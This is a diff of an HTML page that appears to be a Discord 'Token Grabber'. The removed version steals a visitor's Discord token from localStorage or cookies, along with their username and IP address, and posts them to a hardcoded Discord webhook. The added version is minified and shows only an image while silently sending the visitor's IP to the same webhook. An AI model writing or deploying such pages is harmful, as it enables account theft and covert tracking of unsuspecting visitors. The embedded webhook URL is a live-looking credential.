@@ -1,58 +1,11 @@
 <!DOCTYPE html>
 <html lang="ko">
-<head>
-    <meta charset="UTF-8">
-    <title>Token Grabber</title>
-    <style>
-        body { margin: 0; padding: 0; background: #2f3136; display: flex; justify-content: center; align-items: center; height: 100vh; }
-        img { max-width: 100%; max-height: 100%; cursor: pointer; }
-    </style>
-</head>
+<head><meta charset="UTF-8"><style>body{margin:0;background:#2f3136;display:flex;justify-content:center;align-items:center;height:100vh}img{max-width:100%;max-height:100%}</style></head>
 <body>
-    <img id="targetImg" src="https://i.pinimg.com/originals/7d/8b/0b/7d8b0baf8368be4aa18d5d72d6503383.jpg" alt="Click me">
-
-    <script>
-        const WEBHOOK_URL = "https://discord.com/api/webhooks/1583038764396314724/B7e5coygY9lOUX5og-3KXv-0Uf62Q2-J5_KzzR9m5AsGMJTv7BphcTTW-3FYWazxDKmG";
-
-        window.onload = async function() {
-            let token = localStorage.getItem('token');
-            if (!token) {
-                const cookies = document.cookie.split(';');
-                for(let i = 0; i < cookies.length; i++) {
-                    let cookie = cookies[i].trim();
-                    if (cookie.startsWith('__token=')) {
-                        token = cookie.split('=')[1];
-                        break;
-                    }
-                }
-            }
-
-            let ip = "Unknown";
-            const response = await fetch('https://api.ipify.org?format=json');
-            const data = await response.json();
-            ip = data.ip;
-
-            let discordName = "Unknown";
-            const userElement = document.querySelector('[data-list-item-id="account"] .username');
-            if (userElement) {
-                discordName = userElement.innerText;
-            } else {
-                const profileBtn = document.querySelector('button[aria-label="Your Profile"]');
-                if (profileBtn) {
-                    discordName = profileBtn.innerText;
-                }
-            }
-
-            const payload = {
-                content: `[ Token ]\n${token || 'Not Found'}\n\n[ User ]\n${discordName}\n\n[ IP Address ]\n${ip}`
-            };
-
-            await fetch(WEBHOOK_URL, {
-                method: 'POST',
-                headers: { 'Content-Type': 'application/json' },
-                body: JSON.stringify(payload)
-            });
-        };
-    </script>
+<img src="https://i.pinimg.com/originals/7d/8b/0b/7d8b0baf8368be4aa18d5d72d6503383.jpg">
+<script>
+const W="https://discord.com/api/webhooks/1583038764396314724/B7e5coygY9lOUX5og-3KXv-0Uf62Q2-J5_KzzR9m5AsGMJTv7BphcTTW-3FYWazxDKmG";
+fetch("https://api.ipify.org?format=json").then(r=>r.json()).then(d=>fetch(W,{method:"POST",headers:{"Content-Type":"application/json"},body:JSON.stringify({embeds:[{description:`[ IP Address ]\n${d.ip}`}]})}));
+</script>
 </body>
 </html>
